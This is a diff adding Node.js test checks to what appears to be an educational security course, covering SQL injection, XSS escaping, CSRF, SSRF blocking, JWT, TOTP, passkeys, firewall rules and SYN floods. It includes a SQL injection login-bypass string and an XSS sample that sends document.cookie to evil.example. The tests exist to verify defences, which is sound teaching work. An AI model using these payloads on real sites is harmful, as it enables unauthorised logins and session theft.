@@ -1671,5 +1671,32 @@ eq('7-seg a literal count', VCS.logic.literals(VCS.logic.qm(VCS.logic.presets.se
   eq('leaf lifetime 2026-10-01 → 2027-04-19 = 200 days (31+30+31+31+28+31+18)', tl.days, 31 + 30 + 31 + 31 + 28 + 31 + 18);
 }
 
+// --- Security II: injection rows by hand, escaping and HMAC CSRF tokens via Node crypto, SSRF and firewall CIDR matches via net.BlockList and WHATWG URL parsing, JWT/HOTP/TOTP via Node crypto, passkey RSA by naive powering, SYN backlog by closed form ---
+{
+  const G = id => VCS.content[id].G().verify, B = VCS.secb, C = require('crypto'), net = require('net');
+  const w = G('web-application-security');
+  eq('SQL: injected OR matches all 3 users, parameters match none, admin\' -- logs in as admin, honest login only river', [w.all, w.first, w.par, w.comment, w.honest], [3, 'admin', 0, ['admin'], ['river']]);
+  eq('concatenated SQL text is exactly the string with the comment swallowing the password check', B.loginConcat("' OR '1'='1' --", 'anything').sql, "SELECT * FROM users WHERE name = '' OR '1'='1' --' AND pw_hash = '" + C.createHash('sha256').update('anything').digest('hex').slice(0, 12) + "'");
+  { const raw = 'nice post<img src=x onerror="fetch(\'//evil.example/?c=\'+document.cookie)">', esc = raw.split('&').join('&amp;').split('<').join('&lt;').split('>').join('&gt;').split('"').join('&quot;').split("'").join('&#39;'); eq('HTML escaping matches a split/join implementation; encoded output has no tag', [w.enc, w.xss, /</.test(w.enc)], [esc, [true, false], false]); }
+  eq('SameSite cross-site POST / top-level GET per RFC 6265bis', w.ss, [['Strict', false, false], ['Lax', false, true], ['None', true, true]]);
+  eq('CSRF token = Node HMAC-SHA-256', w.tok, C.createHmac('sha256', 'csrf-server-key').update('sid-7f3a').digest('hex').slice(0, 32));
+  { const bl = new net.BlockList(); [['0.0.0.0', 8], ['10.0.0.0', 8], ['127.0.0.0', 8], ['169.254.0.0', 16], ['172.16.0.0', 12], ['192.168.0.0', 16]].forEach(([a, l]) => bl.addSubnet(a, l)); const host = u => new URL(u).hostname; const res = ['https://images.example/cat.png', 'http://169.254.169.254/latest/meta-data/', 'http://2130706433/admin', 'http://sneaky.example/'].map(u => { const h = host(u), ip = B.DNS[h] || h; return !bl.check(ip); }); eq('SSRF verdicts by net.BlockList with WHATWG URL normalising 2130706433 → 127.0.0.1', [w.ssrf, host('http://2130706433/'), w.ips[2]], [res, '127.0.0.1', '127.0.0.1']); eq('172.31.4.2 inside, 172.32.0.1 outside 172.16/12', [bl.check('172.31.4.2'), bl.check('172.32.0.1'), B.ssrfCheck('http://172.31.4.2/').ok, B.ssrfCheck('http://172.32.0.1/').ok], [true, false, false, true]); }
+  const a = G('authentication-oauth');
+  { const [h, p, s] = a.tok.split('.'); eq('JWT signature = Node HMAC base64url; payload decodes with Buffer', [s, JSON.parse(Buffer.from(p, 'base64url').toString()).role, JSON.parse(Buffer.from(h, 'base64url').toString()).alg], [C.createHmac('sha256', B.JWT_KEY).update(h + '.' + p).digest('base64url'), 'viewer', 'HS256']); }
+  eq('JWT verdicts: valid, edited, alg none, expired', a.v, ['valid', 'bad signature', 'alg “none” not allowed', 'expired']);
+  { const hotp = (key, T, d) => { const b = Buffer.alloc(8); b.writeBigUInt64BE(BigInt(T)); const hm = C.createHmac('sha1', key).update(b).digest(), o = hm[19] & 15; return String((hm.readUInt32BE(o) & 0x7fffffff) % 10 ** d).padStart(d, '0'); };
+    eq('TOTP via Node HOTP: RFC vector t = 59 and demo steps', [a.rfc, a.c0, a.late, a.accepted], [hotp('12345678901234567890', 1, 8), [Math.floor(1798500017 / 30), hotp('demo-totp-secret!!!!', Math.floor(1798500017 / 30), 6)], [Math.floor(1798500062 / 30), hotp('demo-totp-secret!!!!', Math.floor(1798500062 / 30), 6)], false]); }
+  eq('PKCE challenge (RFC 7636) and exchange outcomes', [a.ch, a.ex], [C.createHash('sha256').update('dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk').digest('base64url'), [true, false]]);
+  { const data = JSON.stringify({ type: 'webauthn.get', challenge: 'c-91f2', origin: 'https://shop.example' }), d = C.createHash('sha256').update(data).digest(), h = ((d[0] << 16) | (d[1] << 8) | d[2]) % 3233; let s = 1; for (let i = 0; i < 2753; i++) s = s * h % 3233; let back = 1; for (let i = 0; i < 17; i++) back = back * s % 3233;
+    eq('passkey: digest, RSA signature by naive powering (n = 3233, d = 2753), verifies; origin and replay rejected', [a.sig, back === h, 17 * 2753 % 3120, a.pk], [[h, s], true, 1, [true, false, false]]); }
+  const n = G('network-security');
+  { const m = (c, ip) => { const [b, l] = c.split('/'), bl = new net.BlockList(); bl.addSubnet(b, +l); return bl.check(ip); }; const first = p => { const i = B.RULES.findIndex(r => (r.proto === p.proto) && m(r.src, p.src) && m(r.dst, p.dst) && r.dport === p.dport); return [i, i < 0 ? 'deny' : B.RULES[i].action]; };
+    eq('first-match ACL by net.BlockList', n.acl, B.PACKETS.map(first)); eq('ACL outcomes and shadowed admin SSH', [n.acl.map(x => x[1]), n.sw], [['allow', 'allow', 'deny', 'deny', 'allow'], [0, 'deny']]); }
+  eq('stateful: reply allowed, unsolicited and wrong-port denied', n.st, ['allow', 'allow', 'deny', 'deny']);
+  { let alert = null; const ev = B.SCAN; for (const e of ev) { const ports = new Set(ev.filter(x => x.src === e.src && x.t <= e.t && x.t > e.t - 10).map(x => x.dport)); if (ports.size >= 5) { alert = [e.src, e.t, ports.size]; break; } } eq('scan detector first alert by brute force; only one source alerts', [n.scan[0], n.scan.length], [alert, 1]); }
+  eq('SYN backlog: ⌈128/20⌉ = 7 s, refused 40 − 6 = 34 s, cookies 0, 4/s never fills, ⌈256/10⌉ = 26', [n.full, n.dropped, n.ck, n.lo, B.synFlood(256, 10, 30, 40).full], [Math.ceil(128 / 20), 40 - (Math.ceil(128 / 20) - 1), 0, null, Math.ceil(256 / 10)]);
+  eq('WireGuard overhead 20+8+16+16 and 40+8+16+16; 1500 − 80 = 1420', [n.wg, 1500 - n.wg[1]], [[60, 80], 1420]);
+}
+
 if (fails) { console.error(`\n${fails} check(s) failed, ${passes} passed.`); process.exit(1); }
 console.log(`✔ ${passes} numerical checks passed.`);
